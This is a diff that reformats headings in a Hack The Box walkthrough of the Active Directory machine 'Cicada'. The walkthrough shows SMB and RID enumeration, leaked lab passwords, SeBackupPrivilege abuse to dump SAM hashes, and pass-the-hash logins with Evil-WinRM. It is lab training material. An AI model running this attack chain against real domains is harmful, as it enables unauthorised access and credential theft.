@@ -11,6 +11,7 @@ platform: Hack The Box
 os: Windows
 status: retired
 published: true
+cover: images/image-01.png
 eligibility_source: https://labs.hackthebox.com/achievement/machine/1521382/627
 ---
 
@@ -26,7 +27,7 @@ Cicada is a easy-difficulty rated machine on Active Diretory. In this write-up, 
 
 ------------------------------------------------------------------------
 
-### Enumeration
+## Enumeration
 
 ``` bash
 $ nmap -sCV -p- --min-rate=1000 -oN nmap.txt 10.129.231.149     
@@ -97,7 +98,7 @@ echo "10.129.231.149 cicada.htb" | sudo tee -a /etc/hosts
 
 ------------------------------------------------------------------------
 
-Enumerating Shares Available
+### Enumerating Shares Available
 
 Presence of smb on port 445 indicates the presence of shares in the domain. I used netexec (nxc) to enumerate the shares available on the machine using the guest user account.
 
@@ -171,7 +172,7 @@ Best regards,
 Cicada Corp
 ```
 
-Bruteforcing RID’s to find Valid Domain Users
+### Bruteforcing RID’s to find Valid Domain Users
 
 To find valid domain users, I used nxc to bruteforce Relative Identifiers.
 
@@ -261,7 +262,7 @@ SMB         10.129.231.149  445    CICADA-DC        [*] Windows Server 2022 Buil
 SMB         10.129.231.149  445    CICADA-DC        [+] cicada.htb\michael.wrightson:Cicada$M6Corpb*@Lp#nZp!8 
 ```
 
-Checking the Shares Permissions
+### Checking the Shares Permissions
 
 The user did not have different access permissions from the guest account, so this enumeration didn’t provide much.
 
@@ -323,7 +324,7 @@ SMB         10.129.231.149  445    CICADA-DC        NETLOGON        READ        
 SMB         10.129.231.149  445    CICADA-DC        SYSVOL          READ            Logon server share 
 ```
 
-Enumerating the DEV share
+### Enumerating the DEV share
 
 ``` bash
 $ smbclient //cicada.htb/DEV -U david.orelious
@@ -356,7 +357,7 @@ Write-Host "Backup completed successfully. Backup file saved to: $backupFilePath
 
 The DEV share exposes a file backup script which leaks user, emily.oscars password.
 
-Listing user emily’s Share Permissions
+### Listing user emily’s Share Permissions
 
 Interestingly, this user had READ Permissions on the ADMIN\$ share as well as READ & WRITE permission on the C\$ Share. You do not get to see this often on an average domain user.
 
@@ -391,7 +392,9 @@ WINRM       10.129.231.149  5985   CICADA-DC        [+] cicada.htb\emily.oscars:
 
 User emily.oscars authenticates successfully.
 
-Using Evil-WinRM to Access the Remote Machine
+## Foothold
+
+### Using Evil-WinRM to Access the Remote Machine
 
 Evil-WinRM is a client tool that connects to the Windows WinRM services and gives an interactive Powershell session.
 
@@ -409,7 +412,7 @@ Info: Establishing connection to remote endpoint
 *Evil-WinRM* PS C:\Users\emily.oscars.CICADA\Documents> 
 ```
 
-User Flag
+### User Flag
 
 The user flag is stored in the Desktop directory.
 
@@ -427,7 +430,7 @@ Mode                 LastWriteTime         Length Name
 -ar---        11/17/2026   8:04 PM             34 user.txt
 ```
 
-Privilege Escalation
+## Privilege Escalation
 
 I navigated into the Adminstrators’ home Desktop directory, found the root.txt which required elevated permissions to read.
 
@@ -454,7 +457,7 @@ At line:1 char:1
 *Evil-WinRM* PS C:\Users\Administrator\Desktop>
 ```
 
-Listing user Permissions
+### Listing user Permissions
 
 ``` bash
 *Evil-WinRM* PS C:\Users\Administrator\Desktop> whoami /priv
@@ -474,7 +477,7 @@ SeIncreaseWorkingSetPrivilege Increase a process working set Enabled
 
 This user had the SeBackupPrivilege permission enabled. According to [Microsoft](https://learn.microsoft.com/en-us/windows-hardware/drivers/ifs/privileges) allows for file content retrieval dismissing the security descriptor on the file. It’ obviates the need for any ACL-based security checks.
 
-Extracting Password Hashes from the Registry Hive
+### Extracting Password Hashes from the Registry Hive
 
 The Windows registry is a structured store of the operation system and application configuration. It’s organized into keys, subkeys and values. A hive is a substancial portion of the registry. The SAM database holds local account information, including account identifiers as well as protected password-hash data.
 
@@ -520,7 +523,7 @@ Think of SAM as a locked container and SYSTEM as containing the material need to
 
 I exported the SYSTEM registry hive.
 
-Password Extraction with SecretsDump
+### Password Extraction with SecretsDump
 
 SecretsDump from the Impacket library helped extract the password hashes from the provided files.
 
@@ -538,7 +541,7 @@ DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c0
 
 Conceptually, the tool reconstructs the boot key, uses it to recover protected SAM key material and then extracts the account hashes.
 
-Authentication with Evil-WinRm using the hash & Root Flag
+### Authentication with Evil-WinRm using the hash & Root Flag
 
 ``` bash
 $ evil-winrm -i cicada.htb -u Administrator -H '2b87e7c93a3e8a0ea4a581937016f341'
@@ -600,11 +603,3 @@ Mode                 LastWriteTime         Length Name
 ```
 
 Happy Hacking!
-
-Tagged in <a href="https://medium.com/tag/cicadas" class="p-tag">Cicada</a>, <a href="https://medium.com/tag/cybersecurity" class="p-tag">Cybersecurity</a>, <a href="https://medium.com/tag/hackthebox-walkthrough" class="p-tag">Hackthebox Walkthrough</a>
-
-By <a href="https://medium.com/@cyb3rk1ngg" class="p-author h-card">knjoroge</a> on [November 18, 2026](https://medium.com/p/b4a3f92f365b).
-
-<a href="https://medium.com/@cyb3rk1ngg/cicada-htb-b4a3f92f365b" class="p-canonical">Canonical link</a>
-
-Exported from [Medium](https://medium.com) on November 26, 2026.
